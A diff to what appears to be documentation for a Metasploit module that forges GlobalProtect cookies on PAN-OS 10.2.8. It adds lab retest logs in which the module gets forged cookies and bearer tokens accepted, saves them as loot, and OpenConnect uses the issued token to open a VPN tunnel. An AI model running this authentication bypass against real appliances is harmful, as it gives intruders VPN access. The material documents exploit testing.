@@ -128,9 +128,9 @@ The public research and original proof of concept are available in
    requested user and successful context. The check performs authentication
    attempts and can create authentication-log entries or affect lockout counters.
 1. Run `run verbose=true`. The module reports each successful context and saves
-   JSON connection material to loot. The verified forged cookie and issued bearer token are also recorded
-   as credentials when a Framework database is connected. The issued token is
-   marked untried because the module does not establish a VPN tunnel.
+   JSON loot containing the verified forged cookie, issued bearer token, and
+   connection parameters. These service-specific cookies are kept out of the
+   password credential pool. The module does not establish a VPN tunnel.
 1. Repeat `run verbose=true` to verify another execution can obtain credentials.
 1. On a genuine fixed release with legacy cookies disabled, repeat the same
    checks. Failed candidates must not produce a `Vulnerable` result. A rejected
@@ -221,16 +221,21 @@ actual address it observes for the client.
 
 ### PAN-OS 10.2.8 on VMware ESXi
 
-Tested on December 16, 2026 with the portal and gateway configuration described
-above. The target address and VPN username are sanitized. The module ran with
-`CONTEXT both`, `ComputerName msf-panos-0257`, and `VERBOSE true`.
+Retested on December 17, 2026, with the portal and gateway configuration
+shown above and an active PostgreSQL 14 database. The target address and VPN
+username are sanitized. The module used `CONTEXT both` and
+`ComputerName msf-panos-0257`. An explicit `check` was followed by two
+`run verbose=true` executions.
 
 ```text
+[*] Connected to msftest. Connection type: postgresql.
+[*] Added workspace: panos0257_20261217T182010
+[*] Workspace: panos0257_20261217T182010
 RHOSTS => 192.0.2.10
 USERNAME => labuser
 CONTEXT => both
 ComputerName => msf-panos-0257
-VERBOSE => true
+[+] 192.0.2.10:443 - The target is vulnerable. GlobalProtect accepted a forged cookie for labuser (gateway, portal)
 [*] Running module against 192.0.2.10
 [*] Running automatic check ("set AutoCheck false" to disable)
 [*] Trying gateway with certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1
@@ -240,18 +245,38 @@ VERBOSE => true
 [*] The portal did not issue authenticated connection material (HTTP 512)
 [*] Trying portal with certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893
 [+] The target is vulnerable. GlobalProtect accepted a forged cookie for labuser (gateway, portal)
-[!] No active DB -- Credential data will not be saved!
 [+] Gateway accepted the forged cookie for labuser
-[+] Connection material saved to /tmp/panos-0257-lab/msf/loot/20261216182607_default_192.0.2.10_panos.globalprot_579982.json
+[+] Connection material saved to /tmp/panos-0257-retest/msf/loot/20261217122027_panos0257_202612_192.0.2.10_panos.globalprot_928478.json
 [+] Portal accepted the forged cookie for labuser
-[+] Connection material saved to /tmp/panos-0257-lab/msf/loot/20261216182607_default_192.0.2.10_panos.globalprot_013018.json
+[+] Connection material saved to /tmp/panos-0257-retest/msf/loot/20261217122027_panos0257_202612_192.0.2.10_panos.globalprot_155078.json
+[*] Auxiliary module execution completed
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[*] Trying gateway with certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1
+[*] The gateway did not issue authenticated connection material (HTTP 512)
+[*] Trying gateway with certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893
+[*] Trying portal with certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1
+[*] The portal did not issue authenticated connection material (HTTP 512)
+[*] Trying portal with certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893
+[+] The target is vulnerable. GlobalProtect accepted a forged cookie for labuser (gateway, portal)
+[+] Gateway accepted the forged cookie for labuser
+[+] Connection material saved to /tmp/panos-0257-retest/msf/loot/20261217122027_panos0257_202612_192.0.2.10_panos.globalprot_562882.json
+[+] Portal accepted the forged cookie for labuser
+[+] Connection material saved to /tmp/panos-0257-retest/msf/loot/20261217122027_panos0257_202612_192.0.2.10_panos.globalprot_736609.json
 [*] Auxiliary module execution completed
 ```
 
-OpenConnect 9.12-3.3 then used the issued gateway token and the matching
-computer name. The client pinned the lab server's public key and used its
-userspace tunnel mode, leaving the host's routes unchanged. This is the full
-OpenConnect output:
+The database query after both runs confirmed that the service, vulnerability,
+and four loot files were recorded without adding password credentials:
+
+```text
+Database counts: {"credentials": 0, "services": 1, "vulnerabilities": 1, "loot": 4}
+```
+
+OpenConnect 9.12-3.3 then used the second run's issued gateway token and the
+matching computer name. The client pinned the lab server's public key and used
+its userspace tunnel mode, leaving the host's routes unchanged. This is the
+full OpenConnect output:
 
 ```text
 POST https://192.0.2.10/ssl-vpn/getconfig.esp
@@ -261,7 +286,7 @@ SSL negotiation with 192.0.2.10
 Server certificate verify failed: signer not found
 Connected to HTTPS on 192.0.2.10 with ciphersuite (TLS1.2)-(ECDHE-SECP256R1)-(RSA-SHA256)-(AES-256-GCM)
 Got HTTP response: HTTP/1.1 200 OK
-Date: Thu, 17 Dec 2026 00:26:11 GMT
+Date: Thu, 17 Dec 2026 18:20:54 GMT
 Content-Type: application/xml; charset=UTF-8
 Content-Length: 997
 Connection: keep-alive
@@ -279,7 +304,7 @@ TCP_INFO rcv mss 1460, snd mss 1460, adv mss 1460, pmtu 1500
 No MTU received. Calculated 1455 for SSL tunnel. ESP disabled
 POST https://192.0.2.10/ssl-vpn/hipreportcheck.esp
 Got HTTP response: HTTP/1.1 200 OK
-Date: Thu, 17 Dec 2026 00:26:11 GMT
+Date: Thu, 17 Dec 2026 18:20:54 GMT
 Content-Type: application/xml; charset=UTF-8
 Content-Length: 124
 Connection: keep-alive
@@ -292,22 +317,16 @@ Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline'; 
 HTTP body length:  (124)
 Gateway says no HIP report submission is needed.
 Connecting to HTTPS tunnel endpoint ...
-Configured as 192.0.2.13, with SSL connected and ESP disabled
-Session authentication will expire at Sat Dec 13 18:26:07 2036
+Configured as 192.0.2.15, with SSL connected and ESP disabled
+Session authentication will expire at Sun Dec 14 12:20:28 2036
 
 Failed to open /dev/vhost-net: No such file or directory
-Send GPST DPD/keepalive request
-Got GPST DPD/keepalive response
-Send GPST DPD/keepalive request
-Got GPST DPD/keepalive response
-Send GPST DPD/keepalive request
-Got GPST DPD/keepalive response
 POST https://192.0.2.10/ssl-vpn/logout.esp
 SSL negotiation with 192.0.2.10
 Server certificate verify failed: signer not found
 Connected to HTTPS on 192.0.2.10 with ciphersuite (TLS1.2)-(ECDHE-SECP256R1)-(RSA-SHA256)-(AES-256-GCM)
 Got HTTP response: HTTP/1.1 200 OK
-Date: Thu, 17 Dec 2026 00:26:47 GMT
+Date: Thu, 17 Dec 2026 18:20:58 GMT
 Content-Type: application/xml; charset=UTF-8
 Content-Length: 163
 Connection: keep-alive
@@ -322,21 +341,38 @@ Logout successful.
 User cancelled (SIGINT/SIGTERM); exiting.
 ```
 
-The test runner reported:
+The PAN-OS management API independently showed the matching user and computer
+with tunnel type `SSL` and virtual address `192.0.2.15`. OpenConnect exited with
+status 0 after logout, and a subsequent appliance query found zero matching SSL
+tunnels. A single ICMP probe to the appliance's tunnel address `192.0.2.1`
+received no reply. Access to other internal hosts was not tested.
+
+Earlier tests also established tunnels using the forged authentication-override
+cookie and a gateway token with an automatically generated computer name.
+
+### Oversized cookie fields
+
+On the same appliance, setting `HostID` to 300 ASCII `a` characters made the
+cookie too large for both presented 2048-bit RSA keys. The module skipped both
+certificates, returned `Unsupported` from `check`, and reported `BadConfig` from
+a direct run with AutoCheck disabled. It did not save connection material.
 
 ```text
-Userspace tunnel initialized; assigned VPN address: 192.0.2.13
-OpenConnect exit: 0 State file: True
-Console saved: /tmp/panos-0257-lab/openconnect/issued-console.txt
+[*] Trying gateway with certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1
+[*] Skipping gateway certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1: Cookie plaintext is 336 bytes; this RSA key permits 245
+[*] Trying gateway with certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893
+[*] Skipping gateway certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893: Cookie plaintext is 336 bytes; this RSA key permits 245
+[*] 192.0.2.10:443 - This module does not support check. GlobalProtect gateway cookie construction failed: Cookie plaintext is 336 bytes; this RSA key permits 245
+AutoCheck => false
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[*] Trying gateway with certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1
+[*] Skipping gateway certificate SHA-256 a3c9083954f84edad2aa0734e44fa63e4f0d1f02d03e388ec09eb500cf8a98f1: Cookie plaintext is 336 bytes; this RSA key permits 245
+[*] Trying gateway with certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893
+[*] Skipping gateway certificate SHA-256 58a1b0481245c68743cd1c74178dd1aaaa5286ff37dac8c42e5bd32ca828e893: Cookie plaintext is 336 bytes; this RSA key permits 245
+[-] Auxiliary aborted due to failure: bad-config: GlobalProtect gateway cookie construction failed: Cookie plaintext is 336 bytes; this RSA key permits 245
+[*] Auxiliary module execution completed
 ```
-
-PAN-OS independently recorded a `gateway-connected` event and showed the user
-with tunnel type `SSL`. Separate runs also established tunnels using the forged
-authentication-override cookie and a gateway token with an automatically
-generated computer name. All three clients logged out successfully; the final
-appliance query showed no remaining SSL tunnels. A single ICMP probe to the
-appliance's tunnel address received no reply. Access to other internal hosts
-was not tested.
 
 [esxi]: https://docs.paloaltonetworks.com/vm-series/deployment/private-cloud/set-up-a-vm-series-firewall-on-an-esxi-server
 [iso]: https://docs.paloaltonetworks.com/vm-series/getting-started/bootstrap-the-vm-series-firewall/bootstrap-the-vm-series-firewall-on-esxi
